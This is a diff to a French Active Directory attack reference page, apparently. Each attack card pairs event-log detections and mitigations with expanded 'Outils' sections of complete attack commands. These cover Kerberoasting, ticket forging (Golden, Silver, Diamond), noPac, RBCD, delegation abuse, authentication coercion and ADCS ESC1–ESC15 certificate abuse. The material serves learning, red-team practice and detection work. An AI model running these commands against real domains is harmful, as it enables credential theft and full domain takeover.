@@ -333,6 +333,11 @@
       <div class="ad-point"><strong>4769 en rafale</strong> : nombre de SPN distincts demandés par un utilisateur, bien supérieur à son habitude.</div>
       <div class="ad-point"><strong>RC4 forcé</strong> : <code>Options</code> à 0x40810010 et etype 0x17 pour un service qui a une clé AES — signature typique de Rubeus <code>kerberoast</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : mots de passe de service longs (25+ caractères) et aléatoires, comptes gMSA, désactivation de RC4.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-GetUserSPNs domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10 -request -outputfile kerberoast.txt</code> — format hashcat par défaut ; <code>-target-domain domaine-parent.lab</code> pour un domaine voisin, <code>-no-rc4</code> pour ne garder que l&rsquo;AES, <code>-request-user svc-web</code> pour un seul compte.</div>
+      <div class="ad-point"><code>hashcat -m 13100 kerberoast.txt wordlist.txt -r rules/best64.rule</code> (RC4) ; <code>-m 19700</code> pour AES-128 et <code>-m 19800</code> pour AES-256 ; <code>john --format=krb5tgs --wordlist=wordlist.txt kerberoast.txt</code> côté John.</div>
+      <div class="ad-point"><code>nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --kerberoast kerberoast.txt</code> — même collecte en une commande, avec les noms de comptes en commentaire.</div>
+      <div class="ad-point">Côté Windows : <code>Rubeus.exe kerberoast /outfile:hashes.txt /rc4opsec /ldaps</code> (<code>/tgtdeleg</code> pour le TGT de la session sans élévation, <code>/spn:cifs/srv01.domaine.lab</code> pour un SPN précis) ; ciblé sans droit particulier : <code>targetedKerberoast.py -d domaine.lab -u utilisateur -p motdepasse --request-user cible</code> (pose un SPN, demande, retire).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-as-rep-roasting" aria-label="AS-REP Roasting" data-panneau="as-rep-roasting">
       <h2>AS-REP Roasting</h2>
@@ -358,8 +363,8 @@
       <div class="ad-point">Un <code>etype</code> <strong>0x17</strong> (RC4) sur ces demandes : la signature d&rsquo;un outil qui demande explicitement du RC4.</div>
       <div class="ad-point"><strong>Parade</strong> : trouver et corriger les comptes concernés (<code>Get-ADUser -Filter {DoesNotRequirePreAuth -eq $True}</code>), ou les doter d&rsquo;un mot de passe long et surveillé.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-GetNPUsers domaine/ -usersfile comptes.txt -format hashcat -outputfile hashes.txt</code></div>
-      <div class="ad-point"><code>hashcat -m 18200 hashes.txt wordlist.txt</code> ; côté Windows, <code>Rubeus asreproast /format:hashcat</code>.</div>
+      <div class="ad-point"><code>impacket-GetNPUsers domaine.lab/ -usersfile comptes.txt -dc-ip 10.0.0.10 -format hashcat -outputfile asrep.txt</code> — sans <code>-usersfile</code>, un compte quelconque suffit pour énumérer les cibles : <code>impacket-GetNPUsers domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10 -request -outputfile asrep.txt</code>.</div>
+      <div class="ad-point"><code>hashcat -m 18200 asrep.txt wordlist.txt -r rules/best64.rule</code> ; côté Windows (session du domaine) : <code>Rubeus.exe asreproast /domain:domaine.lab /dc:dc01.domaine.lab /format:hashcat /outfile:asrep.txt</code> — <code>/ou:</code> pour une UO, <code>/ldaps</code> pour du LDAP signé.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-golden-ticket" aria-label="Golden Ticket" data-panneau="golden-ticket">
       <h2>Golden Ticket</h2>
@@ -382,8 +387,8 @@
       <div class="ad-point">Comptes qui n&rsquo;existent pas, ou appartiennent à des groupes incohérents, vus côté services (4624, 4672).</div>
       <div class="ad-point"><strong>Parade</strong> : réinitialiser <code>krbtgt</code> <strong>deux fois</strong> à chaque compromission (mot de passe actuel puis historique), et limiter l&rsquo;accès à DCSync (droit <code>Replicating Directory Changes</code>).</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-ticketer -domain domaine.lab -nthash &lt;hash_krbtgt&gt; -domain-sid S-1-5-21-… administrateur</code> puis <code>export KRB5CCNAME=administrateur.ccache</code>.</div>
-      <div class="ad-point">Côté Windows : <code>mimikatz &quot;kerberos::golden /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /krbtgt:&lt;hash&gt; /id:500 /ptt&quot;</code>.</div>
+      <div class="ad-point"><code>impacket-ticketer -domain domaine.lab -domain-sid S-1-5-21-… -aesKey &lt;clé_krbtgt&gt; administrateur</code> puis <code>export KRB5CCNAME=administrateur.ccache</code> — <code>-nthash &lt;hash_krbtgt&gt;</code> pour du RC4 (refusé par les DC récents), <code>-groups 512,513,519</code> et <code>-user-id 500</code> par défaut, <code>-duration</code> en jours.</div>
+      <div class="ad-point">Côté Windows : mimikatz <code>kerberos::golden /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /aes256:&lt;clé_krbtgt&gt; /id:500 /groups:513,512,520,518,519 /startoffset:-10 /endin:600 /renewmax:10080 /ptt</code> — <code>/krbtgt:&lt;hash&gt;</code> ou <code>/rc4:</code> pour du RC4 ; <code>/rodc:&lt;numéro&gt;</code> avec la clé numérotée d&rsquo;un RODC (fiche RODC).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-silver-ticket" aria-label="Silver Ticket" data-panneau="silver-ticket">
       <h2>Silver Ticket</h2>
@@ -410,8 +415,8 @@
       <div class="ad-point"><strong>4769 absent</strong> côté DC alors que le service a bien accepté un ticket : l&rsquo;absence de log est elle-même un indice.</div>
       <div class="ad-point"><strong>Parade</strong> : comptes de service sous gMSA avec mots de passe longs, désactivation de RC4, et validation du PAC par les services qui le permettent.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-ticketer -domain domaine.lab -nthash &lt;hash_service&gt; -spn cifs/srv01.domaine.lab administrateur</code>.</div>
-      <div class="ad-point">Côté Windows : <code>Rubeus silver /user:Administrateur /service:cifs /target:srv01.domaine.lab /rc4:&lt;hash&gt; /ptt</code>.</div>
+      <div class="ad-point"><code>impacket-ticketer -domain domaine.lab -domain-sid S-1-5-21-… -aesKey &lt;clé_du_compte_de_service&gt; -spn cifs/srv01.domaine.lab administrateur</code> — <code>-domain-sid</code> est obligatoire, <code>-nthash &lt;hash_service&gt;</code> pour du RC4 ; puis <code>export KRB5CCNAME=administrateur.ccache</code>.</div>
+      <div class="ad-point">Côté Windows : <code>Rubeus.exe silver /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /service:cifs /target:srv01.domaine.lab /aes256:&lt;clé_du_compte&gt; /ptt</code> (<code>/rc4:&lt;hash&gt;</code> pour du RC4, <code>/groups:512</code> pour un PAC d&rsquo;admin) ; mimikatz <code>kerberos::golden /domain:domaine.lab /sid:… /rc4:&lt;hash_du_compte&gt; /user:Administrateur /service:cifs /target:srv01.domaine.lab /ptt</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-diamond-ticket" aria-label="Diamond Ticket" data-panneau="diamond-ticket">
       <h2>Diamond Ticket</h2>
@@ -433,8 +438,9 @@
       <div class="ad-point">Détections comportementales (Defender for Identity) plutôt que par événements.</div>
       <div class="ad-point"><strong>Parade</strong> : réinitialiser <code>krbtgt</code> deux fois — comme toujours après un vol de clé.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Rubeus diamond /aes256:&lt;clé krbtgt&gt; /user:utilisateur /password:motdepasse /createnetonly:1</code></div>
-      <div class="ad-point">Sapphire : <code>Rubeus sapphire</code> (même principe, PAC partiellement réécrit).</div>
+      <div class="ad-point"><code>Rubeus.exe diamond /krbkey:&lt;clé_AES256_krbtgt&gt; /tgtdeleg /ticketuser:administrateur /ticketuserid:500 /groups:512 /ptt</code> — <code>/tgtdeleg</code> obtient un TGT de la session courante sans identifiant ; <code>/krbkey:</code> est la clé de <code>krbtgt</code>, pas celle de l&rsquo;utilisateur ; <code>/sids:</code> pour ExtraSID.</div>
+      <div class="ad-point">Sans <code>/tgtdeleg</code>, avec les identifiants du compte courant : <code>Rubeus.exe diamond /krbkey:&lt;clé_krbtgt&gt; /user:utilisateur /password:motdepasse /enctype:aes /domain:domaine.lab /dc:dc01.domaine.lab /ticketuser:administrateur /ticketuserid:500 /groups:512 /ptt</code> (ou <code>/ntlm:</code>, <code>/aes256:</code>).</div>
+      <div class="ad-point">Ticket <strong>saphir</strong> : un TGT légitime renouvelé avec la clé <code>krbtgt</code> (PAC signé par le vrai KDC, champs réels conservés). Rubeus n&rsquo;a pas de commande <code>sapphire</code> ; l&rsquo;approximation la plus proche est un <code>kerberos::golden</code> mimikatz avec les <strong>vraies</strong> valeurs du compte (<code>/id</code>, <code>/groups</code>, <code>/startoffset:-10</code>, <code>/endin:600</code>, <code>/renewmax:10080</code>).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-overpass-the-hash" aria-label="Overpass-the-Hash (Pass-the-Key)" data-panneau="overpass-the-hash">
       <h2>Overpass-the-Hash (Pass-the-Key)</h2>
@@ -457,8 +463,8 @@
       <div class="ad-point">Aucun <strong>4776</strong> (validation NTLM) juste avant : la session n&rsquo;est jamais passée par NTLM.</div>
       <div class="ad-point"><strong>Parade</strong> : désactiver RC4, Credential Guard, comptes « Protected Users ».</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Rubeus asktgt /user:utilisateur /rc4:&lt;hash&gt; /ptt</code></div>
-      <div class="ad-point"><code>impacket-getTGT domaine.lab/utilisateur -hashes :&lt;hash&gt;</code></div>
+      <div class="ad-point"><code>Rubeus.exe asktgt /user:utilisateur /domain:domaine.lab /dc:dc01.domaine.lab /rc4:&lt;hash&gt; /ptt /nowrap</code> — <code>/aes256:&lt;clé&gt;</code> pour un TGT AES, <code>/outfile:</code> pour un <code>.kirbi</code> ; équivalent Kekeo <code>tgt::ask /user:utilisateur /domain:domaine.lab /rc4:&lt;hash&gt;</code>.</div>
+      <div class="ad-point"><code>impacket-getTGT domaine.lab/utilisateur -hashes :&lt;hash&gt; -dc-ip 10.0.0.10</code> puis <code>export KRB5CCNAME=utilisateur.ccache</code> ; <code>-aesKey &lt;clé&gt;</code> pour un TGT AES, et tout outil Impacket avec <code>-k -no-pass</code>.</div>
       <div class="ad-point">mimikatz <code>sekurlsa::pth /user:utilisateur /rc4:&lt;hash&gt; /domain:domaine.lab</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-unpac" aria-label="unPAC-the-hash" data-panneau="unpac">
@@ -481,8 +487,9 @@
       <div class="ad-point">Difficile sinon : l&rsquo;échange ressemble à une authentification par certificat normale.</div>
       <div class="ad-point"><strong>Parade</strong> : correctif de novembre 2022 (CVE-2022-37966) — le bloc part en AES, indéchiffrable.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>gettgtpkinit.py -pfx-base64 ... domaine/user</code> puis <code>getnthash.py domaine/user</code> (PKINITtools).</div>
-      <div class="ad-point"><code>Rubeus.exe asktgt /user:user /certificate:cert.pfx /getcredentials</code> fait la chaîne complète.</div>
+      <div class="ad-point"><code>gettgtpkinit.py -cert-pfx cert.pfx -pfx-pass mdp domaine.lab/utilisateur utilisateur.ccache</code> (dirkjanm/PKINITtools) — l&rsquo;outil affiche la clé AS-REP ; <code>export KRB5CCNAME=utilisateur.ccache</code>.</div>
+      <div class="ad-point"><code>getnthash.py domaine.lab/utilisateur -key &lt;clé_AS-REP&gt;</code> — demande U2U à soi-même : le PAC contient le hash NT (avant le correctif de novembre 2022, bloc chiffré en DES-CRC).</div>
+      <div class="ad-point">En une commande : <code>Rubeus.exe asktgt /user:utilisateur /domain:domaine.lab /dc:dc01.domaine.lab /certificate:cert.pfx /password:mdp /getcredentials /ptt</code> ; ou <code>certipy auth -pfx utilisateur.pfx -dc-ip 10.0.0.10</code>, qui fait la même chaîne.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-nopac" aria-label="noPac" data-panneau="nopac">
       <h2>noPac</h2>
@@ -504,8 +511,9 @@
       <div class="ad-point"><strong>4768</strong> : demande de TGT pour un compte machine par un utilisateur ordinaire, sans pré-authentification machine attendue.</div>
       <div class="ad-point"><strong>Parade</strong> : correctifs de novembre 2021, et <code>MAQ</code> à zéro sur les OU utilisateur.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>noPac.exe scan -domain domaine.local -user user -pass mdp</code> puis <code>noPac.exe exploit -domain ... -dc ...</code>.</div>
-      <div class="ad-point">Alternatives : <code>Impacket</code> en deux étapes (rename puis U2U), ou <code>MiniNoPac</code>.</div>
+      <div class="ad-point"><code>noPac.exe scan -domain domaine.lab -user utilisateur -pass motdepasse</code> puis <code>noPac.exe -domain domaine.lab -user utilisateur -pass motdepasse -dc dc01.domaine.lab -mAccount pc01 -mPassword 'MotDePasse1!' /service cifs /ptt</code> (cube0x0/noPac, C#) ; variante Python : <code>python noPac.py domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10 --impersonate administrateur -shell</code> ou <code>-dump -just-dc-user domaine.lab/krbtgt</code> (Ridter/noPac).</div>
+      <div class="ad-point">Variante Impacket (TheHackerRecipes) : <code>addcomputer.py -computer-name 'PC01$' -computer-pass 'MotDePasse1!' domaine.lab/utilisateur:motdepasse</code>, <code>addspn.py --clear -t 'PC01$' -u 'DOMAINE\utilisateur' -p motdepasse dc01.domaine.lab</code>, <code>renameMachine.py -current-name 'PC01$' -new-name 'DC01' -dc-ip 10.0.0.10 domaine.lab/utilisateur:motdepasse</code> — <code>renameMachine.py</code> et <code>addspn.py</code> viennent de la PR Impacket #1224, non fusionnée.</div>
+      <div class="ad-point"><code>getTGT.py -dc-ip 10.0.0.10 domaine.lab/DC01:'MotDePasse1!'</code>, renommer en retour (<code>renameMachine.py -current-name 'DC01' -new-name 'PC01$'</code>), puis <code>KRB5CCNAME=DC01.ccache getST.py -self -impersonate administrateur -altservice cifs/DC01 -k -no-pass -dc-ip 10.0.0.10 domaine.lab/DC01</code> et <code>KRB5CCNAME=administrateur.ccache secretsdump.py -just-dc-user krbtgt -k -no-pass -dc-ip 10.0.0.10 dc01.domaine.lab</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-spn-jacking" aria-label="SPN-jacking" data-panneau="spn-jacking">
       <h2>SPN-jacking</h2>
@@ -527,8 +535,9 @@
       <div class="ad-point"><strong>4886 / 4887</strong> : demandes de certificats Machine émises depuis des postes qui n&rsquo;en ont pas l&rsquo;usage.</div>
       <div class="ad-point"><strong>Parade</strong> : correctif de mai 2022, <code>MAQ</code> à zéro, et suppression des droits d&rsquo;écriture inutiles sur les objets machine.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template Machine -machine machine1 -dc-ip 10.0.0.10</code> après la modification d&rsquo;attribut.</div>
-      <div class="ad-point">Énumération : <code>certipy find</code> montre les modèles qui construisent le sujet depuis l&rsquo;annuaire.</div>
+      <div class="ad-point"><code>certipy account -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -user pc01 -dns dc01.domaine.lab update</code> (ou <code>bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp set object pc01 dNSHostName -v dc01.domaine.lab</code>) — sur un compte machine dont on possède le mot de passe.</div>
+      <div class="ad-point"><code>certipy req -u 'pc01$@<span class="ad-a"></span>domaine.lab' -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template Machine</code> — le SAN copie l&rsquo;attribut ; <code>certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10</code> (ou <code>-ldap-shell</code>). Après le correctif de mai 2022, <code>dNSHostName</code> ne peut plus porter le nom d&rsquo;un DC : viser un autre compte machine à SAN.</div>
+      <div class="ad-point"><code>certipy find -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -text -stdout</code> liste les modèles dont le sujet est construit depuis l&rsquo;annuaire (<code>dNSHostName</code> dans le SAN).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-rbcd" aria-label="RBCD" data-panneau="rbcd">
       <h2>RBCD</h2>
@@ -552,8 +561,9 @@
       <div class="ad-point"><strong>4769</strong> avec l&rsquo;option <code>0x40810000</code> (S4U) pour un ticket vers une machine, alors que le compte demandeur n&rsquo;est pas un service connu.</div>
       <div class="ad-point"><strong>Parade</strong> : <code>MachineAccountQuota</code> à 0, audits sur les écritures d&rsquo;attributs de délégation, et revue des droits <code>GenericWrite</code> / <code>GenericAll</code> remis aux comptes du service desk.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-rbcd domaine/user -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -action write</code>.</div>
-      <div class="ad-point"><code>impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/PC-MALVEILLANT$ -hashes :&lt;hash&gt;</code> — puis <code>export KRB5CCNAME</code> et <code>impacket-psexec -k -no-pass</code>.</div>
+      <div class="ad-point"><code>impacket-addcomputer -dc-ip 10.0.0.10 -computer-name PC-MALVEILLANT$ -computer-pass 'MotDePasse1!' domaine.lab/utilisateur:motdepasse</code> — crée un compte machine (MAQ ≥ 1), ou PowerMad <code>New-MachineAccount -MachineAccount PC-MALVEILLANT</code>.</div>
+      <div class="ad-point"><code>impacket-rbcd -action write -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -dc-ip 10.0.0.10 domaine.lab/utilisateur:motdepasse</code> — <code>-action read</code> vérifie le <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code>, <code>-action remove</code> efface.</div>
+      <div class="ad-point"><code>impacket-getST -spn cifs/srv01.domaine.lab -altservice ldap -impersonate administrateur -dc-ip 10.0.0.10 'domaine.lab/PC-MALVEILLANT$:MotDePasse1!'</code> (ou <code>-hashes :&lt;hash&gt;</code>) puis <code>export KRB5CCNAME=administrateur.ccache</code> et <code>impacket-psexec -k -no-pass domaine.lab/administrateur@<span class="ad-a"></span>srv01.domaine.lab</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-contrainte" aria-label="Délégation contrainte classique" data-panneau="delegation-contrainte">
       <h2>Délégation contrainte classique</h2>
@@ -579,8 +589,8 @@
       <div class="ad-point">Énumération régulière des comptes délégataires (<code>findDelegation</code>).</div>
       <div class="ad-point"><strong>Parade</strong> : comptes gMSA, retirer les délégations inutiles, marquer les comptes sensibles <code>NOT_DELEGATED</code>.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-findDelegation domaine.lab/utilisateur:motdepasse</code> — liste les délégations</div>
-      <div class="ad-point"><code>impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/svc-web -hashes :&lt;hash&gt;</code></div>
+      <div class="ad-point"><code>impacket-findDelegation domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10</code> — liste les délégations contraintes, RBCD et non contraintes.</div>
+      <div class="ad-point"><code>impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur -dc-ip 10.0.0.10 domaine.lab/svc-web -hashes :&lt;hash&gt;</code> (ou <code>-aesKey</code>, ou <code>-k -no-pass</code> avec le TGT du compte de service) puis <code>export KRB5CCNAME=administrateur.ccache</code>.</div>
       <div class="ad-point">Rubeus <code>s4u /user:svc-web /rc4:&lt;hash&gt; /impersonateuser:administrateur /msdsspn:cifs/srv01</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-s4u2self" aria-label="S4U2Self" data-panneau="s4u2self">
@@ -606,8 +616,8 @@
       <div class="ad-point"><strong>4769</strong> S4U2Self : nom d&rsquo;utilisateur demandé différent du compte demandeur, souvent avec <code>etype</code> 0x12 (AES).</div>
       <div class="ad-point"><strong>Parade</strong> : marquer sensibles les comptes qui n&rsquo;ont pas besoin de délégation, surveiller les 4769 S4U.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Rubeus s4u /self /impersonateuser:administrateur /altservice:cifs/srv01 /rc4:&lt;hash&gt;</code></div>
-      <div class="ad-point"><code>impacket-getST -self -impersonate administrateur -spn cifs/srv01.domaine.lab domaine/srv01 -hashes :&lt;hash&gt;</code></div>
+      <div class="ad-point"><code>Rubeus.exe s4u /self /user:srv01$ /domain:domaine.lab /dc:dc01.domaine.lab /rc4:&lt;hash_srv01$&gt; /impersonateuser:administrateur /msdsspn:cifs/srv01.domaine.lab /altservice:host /ptt</code> — <code>/self</code> limite à S4U2Self, <code>/altservice</code> étend le ticket aux autres services du même compte.</div>
+      <div class="ad-point"><code>impacket-getST -self -impersonate administrateur -spn cifs/srv01.domaine.lab -dc-ip 10.0.0.10 'domaine.lab/srv01$' -hashes :&lt;hash&gt;</code> (Impacket ≥ 0.12 : <code>-self</code> = S4U2Self seul) ; sans <code>-self</code>, la même commande enchaîne S4U2Proxy.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-non-contrainte" aria-label="Délégation non contrainte" data-panneau="delegation-non-contrainte">
       <h2>Délégation non contrainte</h2>
@@ -629,8 +639,8 @@
       <div class="ad-point"><strong>4768</strong> / <strong>4769</strong> pour des tickets de DC$ vers des hôtes inattendus.</div>
       <div class="ad-point"><strong>Parade</strong> : retirer la case, traiter ces serveurs comme Tier 0, comptes privilégiés « sensibles » / Protected Users, spooler coupé sur les DC.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Rubeus monitor /interval:5 /filteruser:DC$</code> — capture les TGT entrants</div>
-      <div class="ad-point"><code>SpoolSample</code> / <code>printerbug.py</code> pour la coercition</div>
+      <div class="ad-point"><code>Rubeus.exe monitor /targetuser:DC01$ /interval:5 /nowrap</code> sur le serveur en délégation non contrainte — capture le TGT du DC dès qu&rsquo;il s&rsquo;authentifie (<code>Rubeus.exe triage</code> pour lister, <code>Rubeus.exe ptt /ticket:&lt;base64&gt;</code> pour injecter) ; sans élévation : <code>Rubeus.exe harvest /interval:5</code>.</div>
+      <div class="ad-point">Forcer le DC à s&rsquo;authentifier : <code>SpoolSample.exe dc01.domaine.lab srv01.domaine.lab</code> (Windows) ou <code>printerbug.py 'domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>dc01.domaine.lab' srv01.domaine.lab</code> ; <code>PetitPotam.py</code> et <code>dfscoerce.py</code> pour les autres canaux.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc1" aria-label="ESC1" data-panneau="esc1">
       <h2>ESC1</h2>
@@ -658,8 +668,9 @@
       <div class="ad-point"><strong>4886 / 4887</strong> sur la CA : demandes et émissions de certificats par un modèle donné, à comparer avec les usages attendus.</div>
       <div class="ad-point"><strong>Parade</strong> : retirer <code>CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT</code>, exiger une approbation, resserrer les droits d&rsquo;inscription, et appliquer <code>StrongCertificateBindingEnforcement</code>.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy find -dc-ip 10.0.0.10 -u user -p mdp -vulnerable</code>.</div>
-      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ModeleVulnerable -upn administrateur -dc-ip 10.0.0.10</code> puis <code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code>.</div>
+      <div class="ad-point"><code>certipy find -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -vulnerable -stdout</code> — repère les modèles avec <code>ENROLLEE_SUPPLIES_SUBJECT</code> et des droits d&rsquo;inscription larges ; <code>-text -enabled -hide-admins</code> pour le détail.</div>
+      <div class="ad-point"><code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleVulnerable -upn administrateur@<span class="ad-a"></span>domaine.lab -sid S-1-5-21-…-500</code> — <code>-dns dc01.domaine.lab</code> pour un certificat de DC.</div>
+      <div class="ad-point"><code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code> — PKINIT puis U2U : le hash NT de l&rsquo;admin sort (<code>export KRB5CCNAME=administrateur.ccache</code> pour le ticket) ; avec un certificat de DC : <code>-ldap-shell</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc2-esc3" aria-label="ESC2 &amp; ESC3" data-panneau="esc2-esc3">
       <h2>ESC2 &amp; ESC3</h2>
@@ -682,8 +693,8 @@
       <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> avec l&rsquo;EKU agent pour des demandes hors processus légitime.</div>
       <div class="ad-point"><strong>Parade</strong> : un EKU précis par modèle, approbation obligatoire, droits resserrés.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ModeleAgent</code> puis demande pour l&rsquo;admin</div>
-      <div class="ad-point"><code>certipy auth -pfx admin.pfx</code></div>
+      <div class="ad-point">ESC2, comme ESC1 : <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleEsc2 -upn administrateur@<span class="ad-a"></span>domaine.lab -sid S-1-5-21-…-500</code>, puis <code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code>.</div>
+      <div class="ad-point">ESC3 : d&rsquo;abord le certificat d&rsquo;agent, <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleAgent</code> (sans SAN) ; puis <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User -pfx agent.pfx -on-behalf-of 'DOMAINE\administrateur'</code> — le compte est en forme <code>DOMAINE\utilisateur</code>, pas en UPN ; enfin <code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc4" aria-label="ESC4" data-panneau="esc4">
       <h2>ESC4</h2>
@@ -705,8 +716,9 @@
       <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> sur la CA juste après la modification.</div>
       <div class="ad-point"><strong>Parade</strong> : droits d&rsquo;administration des modèles réservés au Tier 0 PKI.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy template -ca REDFISH-CA -template ModeleVulnerable -write-default-configuration</code> — puis retour à la config d&rsquo;origine</div>
-      <div class="ad-point"><code>certipy req</code> et <code>certipy auth</code> comme en ESC1</div>
+      <div class="ad-point"><code>certipy template -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -template ModeleVulnerable -save-configuration modele.json</code> — sauvegarde la configuration d&rsquo;origine.</div>
+      <div class="ad-point"><code>certipy template -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -template ModeleVulnerable -write-default-configuration</code> la rend ESC1 (sujet fourni, ni approbation ni signature) ; puis <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template ModeleVulnerable -upn administrateur@<span class="ad-a"></span>domaine.lab -sid S-1-5-21-…-500</code> et <code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code>.</div>
+      <div class="ad-point">Restaurer ensuite : <code>certipy template -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -template ModeleVulnerable -write-configuration modele.json -no-save</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc6" aria-label="ESC6" data-panneau="esc6">
       <h2>ESC6</h2>
@@ -727,7 +739,8 @@
       <div class="ad-point"><code>certipy find</code> signale le drapeau ; <code>certutil -getreg policy\EditFlags</code> côté CA.</div>
       <div class="ad-point"><strong>Parade</strong> : retirer le drapeau (<code>certutil -setreg policy\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2</code>) et redémarrer le service.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template Utilisateur -upn administrateur</code></div>
+      <div class="ad-point"><code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User -upn administrateur@<span class="ad-a"></span>domaine.lab -sid S-1-5-21-…-500</code> — <code>EDITF_ATTRIBUTESUBJECTALTREGISTRY</code> laisse la CA copier n&rsquo;importe quel SAN.</div>
+      <div class="ad-point"><code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code> (hash NT de l&rsquo;admin) ; <code>-dns dc01.domaine.lab</code> pour un certificat de DC, puis <code>certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10 -ldap-shell</code>. Avec l&rsquo;inscription web : relais ESC8.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc15" aria-label="ESC15" data-panneau="esc15">
       <h2>ESC15</h2>
@@ -749,7 +762,8 @@
       <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> avec des stratégies d&rsquo;application inhabituelles.</div>
       <div class="ad-point"><strong>Parade</strong> : patcher la CA, supprimer les modèles v1 inutilisés, resserrer les droits.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template WebServer -upn administrateur -application-policies 'Client Authentication'</code></div>
+      <div class="ad-point">Variante A (Application Policies) : <code>certipy req -u utilisateur@<span class="ad-a"></span>domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template WebServer -upn administrateur@<span class="ad-a"></span>domaine.lab -sid S-1-5-21-…-500 -application-policies 'Client Authentication'</code>, puis <code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code>.</div>
